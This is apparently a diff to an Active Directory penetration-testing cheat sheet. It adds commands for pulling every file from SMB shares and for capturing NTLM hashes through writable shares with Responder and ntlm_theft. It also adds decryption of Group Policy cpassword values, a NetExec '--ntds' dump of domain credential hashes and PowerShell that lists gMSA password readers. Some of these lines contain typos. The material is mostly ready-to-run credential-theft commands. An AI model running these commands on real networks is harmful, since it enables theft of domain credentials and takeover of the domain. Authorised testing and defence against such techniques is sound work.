@@ -65,8 +65,15 @@ smbclient --realm=corp.local
 > RECURSE on
 > Prompt 
 > mget *
+find . -type f
 
 # Use -t 3600, if file size is large to download.
+
+# SMB Shared Write Permission. Upload each file and capter hash with Responder.
+# https://github.com/Greenwolf/ntlm_theft
+
+# in Groups.xml cpassword
+gpp-decript cpassword
 
 # Enumerate shares
 # Use -k with krb5.conf
@@ -175,6 +182,8 @@ nxc smb $DC_IP -u $USER -p $PASS --shares -k
 nxc smb $DC_IP -u $USER -p $PASS --users
 nxc smb $DC_IP -u $USER -p $PASS --groups
 nxc smb $DC_IP -u $USER -p $PASS --computers
+nxc smb $DC_IP -u $USER -p $PASS --ntds 
+## add --timeout 30 if needed.
 
 # Enumerate logged-on users (requires local admin)
 nxc smb 10.10.10.0/24 -u $USER -p $PASS --loggedon-users
@@ -425,6 +434,13 @@ Invoke-FileFinder -Verbose
 Get-NetFileServer
 
 Invoke-HuntSMBShares -NoPint -OutputDirectory C:\Tools -HostList C:\Tools\servers.txt
+```
+
+```powershell
+Get-ADServiceAccount -Filter * 
+
+# gMSA account password 
+Get-ADServiceAccount -Filter * -Properties PrincipalsAllowedToRetrieveManagedPassword
 
 ```
 
